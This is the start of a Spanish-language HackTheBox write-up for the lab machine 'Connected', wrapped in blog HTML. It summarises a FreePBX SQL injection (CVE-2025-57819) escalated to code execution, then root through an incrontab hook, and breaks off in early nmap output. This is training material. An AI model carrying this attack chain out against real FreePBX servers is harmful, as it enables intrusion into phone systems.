@@ -1,0 +1,976 @@
+<!doctype html><html lang=es data-theme=mono data-theme-options=light,mono data-theme-colors='{"light":"#fcf7e3","mono":"#080808"}' data-color-scheme=dark data-search-category-terms='["hackthebox","tryhackme","cyberseclabs","ctf","bsidesgt","linux","windows","android","freebsd","openbsd","chromeos","easy","medium","hard","insane"]'><head><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1"><title>HackTheBox - Connected - sckull - Blog</title><meta name=description content="Connected corre FreePBX vulnerable a SQL Injection que permite escalar a RCE. Escalamos privilegios a traves de incrontab con un hook de FreePBX."><meta name=author content="sckull"><meta name=robots content="index, follow, max-image-preview:large"><meta name=google-site-verification content="cug_0s4kFi5UbEfBI5hJsscmJ7XdimqECCYfN1EAZq0"><meta name=theme-color content="#080808"><link rel=canonical href=https://sckull.github.io/posts/connected/><link rel=alternate hreflang=es href=https://sckull.github.io/posts/connected/><link rel=alternate hreflang=x-default href=https://sckull.github.io/posts/connected/><link rel=icon type=image/svg+xml href=https://sckull.github.io/favicon.svg><link rel="alternate icon" href=https://sckull.github.io/favicon.ico><link rel=apple-touch-icon href=https://sckull.github.io/apple-touch-icon.png><meta property="og:locale" content="es_GT"><meta property="og:site_name" content="sckull - Blog"><meta property="og:title" content="HackTheBox - Connected"><meta property="og:description" content="Connected corre FreePBX vulnerable a SQL Injection que permite escalar a RCE. Escalamos privilegios a traves de incrontab con un hook de FreePBX."><meta property="og:url" content="https://sckull.github.io/posts/connected/"><meta property="og:type" content="article"><meta property="og:image" content="https://sckull.github.io/posts/connected/cover-card-15.png"><meta property="og:image:alt" content="HackTheBox - Connected"><meta property="article:published_time" content="2026-12-12T00:00:00Z"><meta property="article:modified_time" content="2026-12-12T00:00:00Z"><meta property="article:tag" content="FreePBX"><meta property="article:tag" content="FreePBX-16.0.40.7"><meta property="article:tag" content="python"><meta property="article:tag" content="CVE-2025-57819"><meta property="article:tag" content="incrontab"><meta property="article:tag" content="FreePBX-hooks"><meta property="article:author" content="sckull"><meta name=twitter:card content="summary_large_image"><meta name=twitter:title content="HackTheBox - Connected"><meta name=twitter:description content="Connected corre FreePBX vulnerable a SQL Injection que permite escalar a RCE. Escalamos privilegios a traves de incrontab con un hook de FreePBX."><meta name=twitter:image content="https://sckull.github.io/posts/connected/cover-card-15.png"><meta name=twitter:creator content="@sckull_"><meta name=twitter:site content="@sckull_"><script>(()=>{const e=document.documentElement,t=(e.getAttribute("data-theme-options")||"light,mono").split(","),s=t.includes(e.getAttribute("data-theme"))?e.getAttribute("data-theme"):"mono",o=JSON.parse(e.getAttribute("data-theme-colors")||'{"light":"#fcf7e3","mono":"#080808"}');function i(n,i=!1,a=!1){t.includes(n)||(n=s),e.setAttribute("data-theme",n),e.setAttribute("data-color-scheme",n==="light"?"light":"dark");const r=document.querySelector('meta[name="theme-color"]');if(r&&o[n]&&r.setAttribute("content",o[n]),i)try{localStorage.setItem("theme",n)}catch{}return a&&window.dispatchEvent(new CustomEvent("themechange",{detail:{theme:n}})),n}let n;try{n=localStorage.getItem("theme")}catch{}i(t.includes(n)?n:s),window.blogTheme={themes:t,current:()=>e.getAttribute("data-theme"),next:()=>i(t[(t.indexOf(e.getAttribute("data-theme"))+1)%t.length],!0,!0)}})()</script><script defer src=https://sckull.github.io/js/Chart.min.js></script><link rel=stylesheet href="https://sckull.github.io/fonts/fonts.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/abstracts/variables.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/abstracts/theme-tokens.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/themes/light.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/themes/mono.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/themes/reading.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/base/reset.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/base/animations.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/layout/header.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/layout/grid.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/layout/hero.css?v=bf1422c26a9ac50952585224297516b3"><link rel=stylesheet href="https://sckull.github.io/css/layout/footer.css?v=ef3fd842a64de398d1cd91f772f1e4a1"><link rel=stylesheet href="https://sckull.github.io/css/components/backgrounds.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/sidebar.css?v=a45b284d470425ff465568a5abcfabfb"><link rel=stylesheet href="https://sckull.github.io/css/components/post-card.css?v=0c5e9ada030af9e64e2512467fa233aa"><link rel=stylesheet href="https://sckull.github.io/css/components/pagination.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/lightbox.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/taxo.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/alert.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/notices.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/button.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/tabs.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/showcase-shortcodes.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/infobox.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/syntax/code.css?v=7fba65bd33c3513854e4a29c465dba84"><link rel=stylesheet href="https://sckull.github.io/css/pages/single.css?v=2ee22c4f035206eb6a932727e560dad5"><link rel=stylesheet href="https://sckull.github.io/css/pages/about.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/pages/archive.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/pages/notfound.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/components/browsing.css?v=1797106045"><link rel=stylesheet href="https://sckull.github.io/css/base/responsive.css?v=a9a0751175a198a294f0c185b3c227df"><script type=application/ld+json>{"@context":"https://schema.org","@type":"BlogPosting","author":[{"@type":"Person","name":"sckull","url":"https://sckull.github.io/"}],"dateModified":"2026-12-12T00:00:00Z","datePublished":"2026-12-12T00:00:00Z","description":"Connected corre FreePBX vulnerable a SQL Injection que permite escalar a RCE. Escalamos privilegios a traves de incrontab con un hook de FreePBX.","headline":"HackTheBox - Connected","image":"https://sckull.github.io/posts/connected/cover-card-15.png","inLanguage":"es","keywords":["FreePBX","FreePBX-16.0.40.7","python","CVE-2025-57819","incrontab","FreePBX-hooks"],"mainEntityOfPage":{"@id":"https://sckull.github.io/posts/connected/","@type":"WebPage"},"publisher":{"@type":"Person","name":"sckull","url":"https://sckull.github.io/"},"wordCount":5847}</script><script type=application/ld+json>{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","item":"https://sckull.github.io/","name":"sckull - Blog","position":1},{"@type":"ListItem","item":"https://sckull.github.io/posts/","name":"Posts","position":2},{"@type":"ListItem","item":"https://sckull.github.io/posts/connected/","name":"HackTheBox - Connected","position":3}]}</script><script async src="https://www.googletagmanager.com/gtag/js?id=G-2M568SGK9N"></script><script>window.dataLayer=window.dataLayer||[];function gtag(){dataLayer.push(arguments)}gtag("js",new Date),gtag("config","G-2M568SGK9N")</script></head><body><div class=bg-webgl id=bgWebgl aria-hidden=true><canvas id=bgCanvas></canvas></div><div class=site-header-group id=siteHeaderGroup><header class=site-header><div class=border-header><div class=header-inner><a class=brand href=https://sckull.github.io/><span class=brand-mark aria-hidden=true><svg viewBox="0 0 98 75" fill="currentColor" overflow="visible"><path stroke="currentColor" stroke-width="1.6" stroke-linejoin="round" d="M0 42c1.21-.12 2.42-.16 3.63-.16s2.42.0 3.63-.14 2.42-.1 3.63-.13 2.42.0 3.63-.13a31.44 31.44.0 013.63-.1 11.64 11.64.0 003.63-.1c1.21.0 2.42.0 3.63-.08s2.42-.06 3.63-.08S31.46 41 32.67 41s2.42.0 3.63-.05 2.42.0 3.63.0 2.42-.06 3.63.0 2.42.0 3.63.0 2.41.0 3.62.0a29.31 29.31.0 013.63.0 22 22 0 013.63.0 29.31 29.31.0 003.63.0 21 21 0 013.63.05c1.21-.1 2.42.09 3.63.06s2.42.0 3.63.08 2.42.08 3.63.08 2.42.0 3.63.1 2.42.07 3.63.1 2.42.06 3.63.13 2.42.09 3.63.13 2.42.15 3.63.14 2.42.0 3.63.16c-1.21.11-2.42.15-3.63.16s-2.42.12-3.63.14-2.42.12-3.63.13-2.42.0-3.63.13-2.42.07-3.63.1-2.42.13-3.63.1-2.42.06-3.63.08-2.42.06-3.63.08-2.42.11-3.63.06-2.42.1-3.63.05-2.42.0-3.63.0-2.42.09-3.63.0S52 43 50.81 43.1s-2.41-.06-3.62.0-2.42.0-3.63.0-2.42.1-3.63.0a33.81 33.81.0 00-3.63.0L32.67 43c-1.21.0-2.42-.09-3.63-.06s-2.42.0-3.63-.08-2.42.0-3.63-.08-2.42-.19-3.63-.1a31.44 31.44.0 00-3.63-.1c-1.21.0-2.42-.08-3.63-.13s-2.42.0-3.63-.13a31.47 31.47.0 00-3.63-.14A20.06 20.06.0 010 42zM49 0c.12 2.28.27 4.08.43 5.87s.35 3.75.55 5.43c.2 1.87.54 1.63.67 5 .2 5.17.25 3.71.54 5.14s.56 3 .88 4.3 1 1.74 1.32 2.89.75 2.06 1.15 3.23c.41 1 .83 1.93 1.28 2.79s.91 1.56 1.39 2.35a12.26 12.26.0 001.52 1.91c.52.45 1.07 1 1.63 1.47a11.7 11.7.0 001.76 1c.61.24 1.23.35 1.88.59a6.35 6.35.0 00-2.21.67 14 14 0 00-2 1.13 14.88 14.88.0 00-1.87 1.61c-.6.62-1.43 1-2 1.59a18.31 18.31.0 00-1.41 2.37A26.4 26.4.0 0052.81 53c-.42 1.14-.35 2.32-.72 3.47-.37 1.33-.71 2.81-1 3.94-.32 1.4-.6 2.8-.86 4.39s-.49 3.15-.69 4.87S49.15 73 49 75c-.15-1.94-.32-3.53-.52-5.33s-.43-3.32-.69-4.87-.54-3.09-.86-4.39c-.31-1.46-.65-2.77-1-3.94-.37-1.34-.45-2.73-.87-3.8s-1-1.94-1.48-3.08a26.29 26.29.0 00-1.75-2.12 21.39 21.39.0 00-1.7-2.06 5.74 5.74.0 00-1.87-1.61c-.65-.26-1.33-.91-2-1.13A10.64 10.64.0 0034 42a7.89 7.89.0 001.88-.59 9.07 9.07.0 001.76-1c.56-.41 1.11-1 1.63-1.47s1-1.33 1.52-1.91a22.43 22.43.0 001.39-2.35c.45-.84.87-1.86 1.28-2.79s.79-2 1.15-3.23.71-2.35 1-3.67.63-2.69.92-4.11.55-3 .79-4.55.47-3.3.67-5 .39-3.57.55-5.43S48.88 2 49 0zM26 28a33.76 33.76.0 00.93 4.91 17.53 17.53.0 001.3 3.55 12.25 12.25.0 001.63 2.48 7.9 7.9.0 001.94 1.75c.69.5 1.42.79 2.2 1.31a8.94 8.94.0 00-2.47.88 9.73 9.73.0 00-2 1.57 11.11 11.11.0 00-1.6 2.2 16.33 16.33.0 00-1.16 2.76A21.58 21.58.0 0026 52.67a19.36 19.36.0 00-.73-3.26 12.8 12.8.0 00-1.16-2.76 8.79 8.79.0 00-1.6-2.2 9.41 9.41.0 00-2-1.57A5.56 5.56.0 0018 42a6.24 6.24.0 002.47-1 6.19 6.19.0 002-1.88 12.78 12.78.0 001.6-2.8 17.65 17.65.0 001.16-3.72A35.52 35.52.0 0026 28zm46 0a40.74 40.74.0 00.51 4.45 23.81 23.81.0 00.86 3.43 11.89 11.89.0 001.2 2.55 7.66 7.66.0 001.51 1.78 7.55 7.55.0 001.82 1.15A7.33 7.33.0 0080 42c-.91.36-1.74.81-2.5 1.19a13.79 13.79.0 00-2 1.61 12 12 0 00-1.59 2.08 14.41 14.41.0 00-1.15 2.61A20.9 20.9.0 0072 52.67a23.68 23.68.0 00-.73-3.26 18.7 18.7.0 00-1.16-2.76 11.11 11.11.0 00-1.6-2.2 9.41 9.41.0 00-2-1.57A12 12 0 0064 42a7.5 7.5.0 002.47-1 7 7 0 002-1.88 14.36 14.36.0 001.6-2.8 23.32 23.32.0 001.16-3.72A38.16 38.16.0 0072 28zM8 35a15 15 0 00.82 3.57 6.34 6.34.0 001.5 2.33A5.42 5.42.0 0012.5 42a5.25 5.25.0 00-2.18.88 3.77 3.77.0 00-1.5 1.66A6.58 6.58.0 008 47a7.83 7.83.0 00-.82-2.46 4.73 4.73.0 00-1.5-1.66A4.28 4.28.0 003.5 42a4.57 4.57.0 002.18-1.1 6 6 0 001.5-2.33A15.37 15.37.0 008 35zm82 0a15.49 15.49.0 00.82 3.57 6.61 6.61.0 001.5 2.33A4.66 4.66.0 0094.5 42a5.25 5.25.0 00-2.18.88 4.41 4.41.0 00-1.5 1.66A7.19 7.19.0 0090 47a7.92 7.92.0 00-.82-2.46 5.67 5.67.0 00-1.5-1.66A7.59 7.59.0 0085.5 42a4.57 4.57.0 002.18-1.1 6 6 0 001.5-2.33A14.46 14.46.0 0090 35z"/><path d="M0 42q49-2.2 98 0-49 2.21-98 0zM49 0c.12 2 .27 4 .43 5.87s.07 4.06.27 5.87.2 3.17.45 4.67c.24 1.7.23 3.13.52 4.66C51 22.44 52 23.68 52.36 25s.66 2.48 1 3.67.75 2.21 1.15 3.23.83 1.93 1.28 2.79Q59.15 41.07 64 42a12.34 12.34.0 00-7.81 5.47A24.41 24.41.0 0054.65 50a26.5 26.5.0 00-1.36 3 30.07 30.07.0 00-1.2 3.46c-.37 1.21-.71 2.78-1 3.94-.32 1.46-.6 2.85-.86 4.39s-.49 3.17-.69 4.87S49.15 73.15 49 75c-.15-1.85-.32-3.63-.52-5.33s-.43-3.32-.69-4.87-.54-3-.86-4.39-.26-3-.63-4.22-1.16-2.08-1.59-3.19-.45-3-.93-3.9A13 13 0 0034 42a9.62 9.62.0 005.27-3.09A13.86 13.86.0 0040.79 37a14.88 14.88.0 001.39-2.35 14.2 14.2.0 001.28-2.79c.4-1.13.79-2.27 1.15-3.23s-.27-1.56.06-2.82 1.6-3.49 1.89-5 .55-3.16.79-4.55c.24-1.55.47-3.41.67-5s.39-3.54.55-5.43S48.88 2 49 0zM30.22 35.56C31.89 44.81 38.56 41 31.33 42c-4.48.85-6.81.74-7.66 6.56C22.81 42.74 22.48 42.85 18 42 22.48 41.15 29.37 44 30.22 35.56zm38 1.29c.67 10 14.94 4 19.42 4.9-4.56 1.67-8.75-1.53-9 5.25-.86-5.81-10.19-4.15-14.67-5C52.67 42.06 67.37 45.33 68.22 36.85zM8 35q.72 6.28 4.5 7c-2.52.48-1.87-.45-2.35 2.41C9.67 41.55 6 42.48 3.5 42Q7.28 41.28 8 35zm83.33 3.61c.48 4.19.65 2.91 3.17 3.39q-3.78.72-4.5 5c-.48-2.85 1-4.6-1.49-5.08C91 41.44 90.85 42.8 91.33 38.61z"/></svg></span>
+<span class=brand-text>sckull</span></a><nav class=nav><a href=https://sckull.github.io/archive/>Archive</a>
+<a href=https://sckull.github.io/tags/>Tags</a><div class=nav-dropdown><button type=button class=nav-dropdown-toggle aria-haspopup=true aria-expanded=false aria-controls=nav-dropdown-ctf><span class=nav-dropdown-toggle-text>CTF</span> <svg width="10" height="10" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M6 9l6 6 6-6"/></svg></button><div class=nav-dropdown-menu id=nav-dropdown-ctf><a href=https://sckull.github.io/categories/hackthebox/>HackTheBox</a>
+<a href=https://sckull.github.io/categories/tryhackme/>TryHackMe</a>
+<a href=https://sckull.github.io/categories/cyberseclabs/>CyberSecLabs</a></div></div><a href=https://sckull.github.io/notes/>Notes</a>
+<a href=https://sckull.github.io/about/>About</a></nav><div class=header-actions><button class="icon-btn mobile-search-toggle" id=mobileSearchToggle aria-label=Search title=Search>
+<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.3-4.3"/></svg>
+</button>
+<button class=icon-btn id=themeToggle aria-label="Toggle theme" title="Toggle theme">
+<svg class="icon-sun" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2m0 16v2M4.93 4.93l1.41 1.41M19.07 4.93l-1.41 1.41M2 12h2m16 0h2M6.34 17.66l-1.41 1.41m14.14.0-1.41 1.41"/></svg>
+<svg class="icon-moon" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 3a6 6 0 009 9 9 9 0 11-9-9z"/></svg>
+</button>
+<button class="icon-btn nav-toggle" id=navToggle aria-label=Menu title=Menu>
+<svg class="icon-menu" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="4" x2="20" y1="12" y2="12"/><line x1="4" x2="20" y1="6" y2="6"/><line x1="4" x2="20" y1="18" y2="18"/></svg>
+<svg class="icon-close" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" style="display:none"><path d="M18 6 6 18"/><path d="M6 6l12 12"/></svg></button></div></div></div></header><div class=mobile-toc-container id=mobileTocContainer><details class=mobile-toc><summary class=mobile-toc-summary><span class=mobile-toc-progress><svg viewBox="0 0 24 24" width="16" height="16" aria-hidden="true"><circle class="mobile-toc-progress-track" cx="12" cy="12" r="10" fill="none" stroke-width="2"/><circle class="mobile-toc-progress-bar" id="mobileTocProgressCircle" cx="12" cy="12" r="10" fill="none" stroke-width="2" transform="rotate(-90 12 12)"/></svg>
+</span><span class=mobile-toc-title id=mobileTocTitle>Contents</span>
+<span class=mobile-toc-chevron><svg width="10" height="10" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M6 9l6 6 6-6"/></svg></span></summary><nav class="mobile-toc-nav toc-nav" data-expanded=true><nav id=MobileTableOfContents><ul><li><a href=#informacion-de-la-maquina>Informacion de la maquina</a></li><li><a href=#recon>Recon</a><ul><li><a href=#nmap>nmap</a></li><li><a href=#web-site---puerto-80>Web Site - Puerto 80</a></li><li><a href=#web-site---puerto-443>Web Site - Puerto 443</a></li></ul></li><li><a href=#user---asterisk>User - Asterisk</a><ul><li><a href=#freepbx---cve-2025-57819>FreePBX - CVE-2025-57819</a></li><li><a href=#shell>Shell</a></li><li><a href=#database>DataBase</a></li></ul></li><li><a href=#privesc>Privesc</a><ul><li><a href=#incron--freepbx-hooks>Incron + FreePBX Hooks</a></li></ul></li><li><a href=#loot>Loot</a><ul><li><a href=#hashes>Hashes</a></li></ul></li></ul></nav></nav></details></div></div><div class=search-backdrop id=searchBackdrop></div><div class=mobile-search id=mobileSearch><button class=mobile-search-close id=mobileSearchClose aria-label="Close search">
+<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M18 6 6 18"/><path d="M6 6l12 12"/></svg></button><div class=search-box><label for=mobileSearchInput class=sr-only>Search</label>
+<input id=mobileSearchInput type=text placeholder=Search autocomplete=off>
+<button aria-label=Search><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.3-4.3"/></svg></button><div class=search-results></div></div></div><div class="container no-sidebar"><main class=main><div class=single-wrap><article class="article article-single article-single--showcase"><div class="article-header article-header--editorial"><div class=article-header-text><h1>HackTheBox - Connected</h1><div class=article-meta><span class=post-author><img src=https://sckull.github.io/images/author.jpg alt=sckull class=post-avatar onerror='this.onerror=null,this.src="https://sckull.github.io/images/author.jpg"'>
+<a href=https://sckull.github.io/about/ class=author-link>sckull</a>
+</span><span class=article-meta-timing><span class=sep aria-hidden=true>·</span>
+<span>December 12, 2026</span>
+<span class=sep aria-hidden=true>·</span>
+<span>3 min read</span>
+</span><span class=article-tags-control><span class=sep aria-hidden=true>·</span>
+<button class="article-tags-more article-topics-toggle" type=button aria-expanded=false aria-controls=article-topics>Tags</button></span><nav id=article-topics class="article-tags article-tags-extra" aria-label=Tags hidden><a class=tag href=https://sckull.github.io/tags/freepbx/># FreePBX</a><a class=tag href=https://sckull.github.io/tags/freepbx-16.0.40.7/># FreePBX-16.0.40.7</a><a class=tag href=https://sckull.github.io/tags/python/># python</a><a class=tag href=https://sckull.github.io/tags/cve-2025-57819/># CVE-2025-57819</a><a class=tag href=https://sckull.github.io/tags/incrontab/># incrontab</a><a class=tag href=https://sckull.github.io/tags/freepbx-hooks/># FreePBX-hooks</a></nav></div></div><img src=https://sckull.github.io/posts/connected/cover-15.png alt="HackTheBox - Connected" width=1600 height=900 class=article-cover loading=eager fetchpriority=high></div><div class=article-content><h2 id=informacion-de-la-maquina>Informacion de la maquina</h2><p>Connected corre FreePBX vulnerable a SQL Injection que permite escalar a RCE a traves de la creacion de cronjobs, esto permitio el acceso a la maquina. Escalamos privilegios a traves de incrontab con un hook de FreePBX que ejecuta un script donde el usuario tenia permisos de escritura.</p><div class="infobox infobox--stack htb-table infobox--refined"><div class=infobox-stack-header><span class=infobox-title-group><img src=box-icon.png alt aria-hidden=true class=infobox-box-icon><a href=https://app.hackthebox.com/machines/906>Connected</a></span></div><div class=infobox-toprow><div class=infobox-stat><span class=infobox-stat-label>Dificultad</span><span class=infobox-stat-value><span class="diff-badge diff-easy">FACIL</span></span></div><div class=infobox-stat><span class=infobox-stat-label>OS</span><span class=infobox-stat-value>Linux <img src=https://sckull.github.io/images/icons/linux.svg alt aria-hidden=true style=height:16px;vertical-align:middle></span></div><div class=infobox-stat><span class=infobox-stat-label>Fecha de Salida</span><span class=infobox-stat-value>2026-06-06</span></div></div><div class=infobox-row><span class=infobox-label>Maker</span><span class=infobox-value><a href=https://app.hackthebox.com/users/541515>PJ131</a></span></div><div class=infobox-row><span class=infobox-label>First User Blood</span><span class=infobox-value><span class="diff-badge blood-user"><a href=https://app.hackthebox.com/users/377742>Ap4sh</a> <span class=infobox-blood-time>(0H 4M 0S)</span></span></span></div><div class=infobox-row><span class=infobox-label>First Root Blood</span><span class=infobox-value><span class="diff-badge blood-root"><a href=https://app.hackthebox.com/users/377742>Ap4sh</a> <span class=infobox-blood-time>(0H 8M 42S)</span></span></span></div><div class="infobox-row infobox-row--chart"><span class=infobox-label>Rated Difficulty</span><span class=infobox-value><div class="chart-container chart-container--htb"><canvas id=chart-6424fabe17e7d5cc70b9b303e23c8440 data-chart-variant=htb></canvas></div><script>document.addEventListener("DOMContentLoaded",function(){const e=document.getElementById("chart-6424fabe17e7d5cc70b9b303e23c8440");if(!e)return;const n=e.getContext("2d"),s=e.dataset.chartVariant||"";function o(){return window.Chart?Promise.resolve():(window.__chartMinLoad||(window.__chartMinLoad=new Promise(function(e){const t=document.createElement("script");t.src="https://sckull.github.io/js/Chart.min.js",t.onload=e,document.head.appendChild(t)})),window.__chartMinLoad)}function i(e){const o=e||document.documentElement.getAttribute("data-color-scheme")==="dark",n=o?"rgba(255,255,255,0.35)":"rgba(0,0,0,0.1)",s=o?"rgba(255,255,255,0.65)":"#666";Chart.defaults.global.maintainAspectRatio=!1,Chart.defaults.global.defaultColor=n,Chart.defaults.global.defaultFontColor=s,Chart.defaults.global.defaultFontFamily=getComputedStyle(document.body).fontFamily,Chart.defaults.scale.gridLines.color=n,Chart.defaults.scale.ticks.fontColor=s;var t=Chart.scaleService&&Chart.scaleService.defaults&&Chart.scaleService.defaults.radialLinear;t&&(t.angleLines&&(t.angleLines.color=n),t.gridLines&&(t.gridLines.color=n),t.pointLabels&&(t.pointLabels.fontColor=s),t.ticks&&(t.ticks.fontColor=s,t.ticks.backdropColor=o?"rgba(255,255,255,0.08)":"rgba(255,255,255,0.75)"))}const a={data:{datasets:[{backgroundColor:["#9fef00","#9fef00","#9fef00","#ffaf00","#ffaf00","#ffaf00","#ffaf00","#ff3e3e","#ff3e3e","#ff3e3e"],data:[2178,1893,3371,2236,1121,500,388,153,59,161],label:"User Rated Difficulty"}],labels:["Cake","VeryEasy","Easy","TooEasy","Medium","BitHard","Hard","TooHard","ExHard","BrainFuck"]},options:{legend:{display:!1},responsive:!0,scales:{xAxes:[{display:!1}],yAxes:[{display:!1}]}},type:"bar"};function t(e){i(!!e.variant),e.chart=new Chart(e.ctx,e.cloneCfg())}try{Promise.all([o(),document.fonts.ready]).then(function(){const e={ctx:n,chart:null,variant:s,cloneCfg:function(){return JSON.parse(JSON.stringify(a))}};t(e),window.__themedCharts=window.__themedCharts||[],window.__themedCharts.push(e),window.__themedChartsListening||(window.__themedChartsListening=!0,window.addEventListener("themechange",function(){window.__themedCharts.forEach(function(e){e.chart.destroy(),t(e)})}))})}catch(t){console.error("chart render error",t),e.parentElement.innerHTML="<pre>"+t+"</pre>"}})</script></span></div><div class="infobox-row infobox-row--chart"><span class=infobox-label>Machine Matrix</span><span class=infobox-value><div class="chart-container chart-container--htb"><canvas id=chart-59bd8f1015f6ea6f85cd25d096efdffa data-chart-variant=htb></canvas></div><script>document.addEventListener("DOMContentLoaded",function(){const e=document.getElementById("chart-59bd8f1015f6ea6f85cd25d096efdffa");if(!e)return;const n=e.getContext("2d"),s=e.dataset.chartVariant||"";function o(){return window.Chart?Promise.resolve():(window.__chartMinLoad||(window.__chartMinLoad=new Promise(function(e){const t=document.createElement("script");t.src="https://sckull.github.io/js/Chart.min.js",t.onload=e,document.head.appendChild(t)})),window.__chartMinLoad)}function i(e){const o=e||document.documentElement.getAttribute("data-color-scheme")==="dark",n=o?"rgba(255,255,255,0.35)":"rgba(0,0,0,0.1)",s=o?"rgba(255,255,255,0.65)":"#666";Chart.defaults.global.maintainAspectRatio=!1,Chart.defaults.global.defaultColor=n,Chart.defaults.global.defaultFontColor=s,Chart.defaults.global.defaultFontFamily=getComputedStyle(document.body).fontFamily,Chart.defaults.scale.gridLines.color=n,Chart.defaults.scale.ticks.fontColor=s;var t=Chart.scaleService&&Chart.scaleService.defaults&&Chart.scaleService.defaults.radialLinear;t&&(t.angleLines&&(t.angleLines.color=n),t.gridLines&&(t.gridLines.color=n),t.pointLabels&&(t.pointLabels.fontColor=s),t.ticks&&(t.ticks.fontColor=s,t.ticks.backdropColor=o?"rgba(255,255,255,0.08)":"rgba(255,255,255,0.75)"))}const a={data:{datasets:[{backgroundColor:"rgba(75, 162, 189,0.5)",borderColor:"#4ba2bd",data:[5.4,4.9,5.9,4.1,5.1],label:"User Rate"},{backgroundColor:"rgba(154, 204, 20,0.5)",borderColor:"#9acc14",data:[0,0,0,0,0],label:"Maker Rate"}],labels:["Enumeration","Real-Life","CVE","Custom Explotation","CTF-Like"]},options:{legend:{display:!1},scale:{angleLines:{color:"rgba(255, 255, 255,0.6)"},gridLines:{color:"rgba(255, 255, 255,0.6)"},ticks:{backdropColor:"rgba(0,0,0,0)",display:!1}}},type:"radar"};function t(e){i(!!e.variant),e.chart=new Chart(e.ctx,e.cloneCfg())}try{Promise.all([o(),document.fonts.ready]).then(function(){const e={ctx:n,chart:null,variant:s,cloneCfg:function(){return JSON.parse(JSON.stringify(a))}};t(e),window.__themedCharts=window.__themedCharts||[],window.__themedCharts.push(e),window.__themedChartsListening||(window.__themedChartsListening=!0,window.addEventListener("themechange",function(){window.__themedCharts.forEach(function(e){e.chart.destroy(),t(e)})}))})}catch(t){console.error("chart render error",t),e.parentElement.innerHTML="<pre>"+t+"</pre>"}})</script></span></div></div><h2 id=recon>Recon</h2><h3 id=nmap>nmap</h3><p><code>nmap</code> muestra multiples puertos abiertos: http (80), https (443) y ssh (22).</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl><span class=c1># Nmap 7.99 scan initiated Sat Jun  6 17:06:34 2026 as: /usr/lib/nmap/nmap --privileged -p22,80,443 -sV -sC -oN nmap_scan 10.129.64.248</span>
+</span></span><span class=line><span class=ln> 2</span><span class=cl>Nmap scan report <span class=k>for</span> 10.129.64.248
+</span></span><span class=line><span class=ln> 3</span><span class=cl>Host is up <span class=o>(</span>0.26s latency<span class=o>)</span>.
+</span></span><span class=line><span class=ln> 4</span><span class=cl>
+</span></span><span class=line><span class=ln> 5</span><span class=cl>PORT    STATE SERVICE  VERSION
+</span></span><span class=line><span class=ln> 6</span><span class=cl>22/tcp  open  ssh      OpenSSH 7.4 <span class=o>(</span>protocol 2.0<span class=o>)</span>
+</span></span><span class=line><span class=ln> 7</span><span class=cl><span class=p>|</span> ssh-hostkey: 
+</span></span><span class=line><span class=ln> 8</span><span class=cl><span class=p>|</span>   <span class=m>2048</span> 4e:60:38:6f:e7:78:6c:ca:58:62:a1:f1:56:ae:8d:30 <span class=o>(</span>RSA<span class=o>)</span>
+</span></span><span class=line><span class=ln> 9</span><span class=cl><span class=p>|</span>   <span class=m>256</span> 12:41:55:26:9d:ad:3d:e8:bf:4e:31:aa:d7:d1:a5:d2 <span class=o>(</span>ECDSA<span class=o>)</span>
+</span></span><span class=line><span class=ln>10</span><span class=cl><span class=p>|</span>_  <span class=m>256</span> 8e:b6:96:e0:21:83:5d:1d:ce:8d:e2:6a:dd:38:c6:75 <span class=o>(</span>ED25519<span class=o>)</span>
